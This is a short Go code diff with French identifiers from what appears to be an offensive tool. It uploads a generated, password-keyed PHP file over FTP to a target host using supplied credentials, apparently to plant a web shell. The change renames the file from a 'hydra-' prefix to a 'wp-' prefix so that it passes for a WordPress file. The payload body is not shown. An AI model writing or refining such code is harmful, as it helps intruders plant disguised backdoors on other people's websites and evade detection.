@@ -29,7 +29,7 @@ func Deployer(ctx context.Context, cible string, preuves Preuves) (string, error
 		return "", fmt.Errorf("identifiants FTP incomplets")
 	}
 	motDePasse := MotDePasse()
-	nom := "hydra-" + strings.ToLower(motDePasse[:6]) + ".php"
+	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
 	contenu := Charge(motDePasse)
 	chemin, err := ftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, true, nom, contenu)
 	if err != nil {
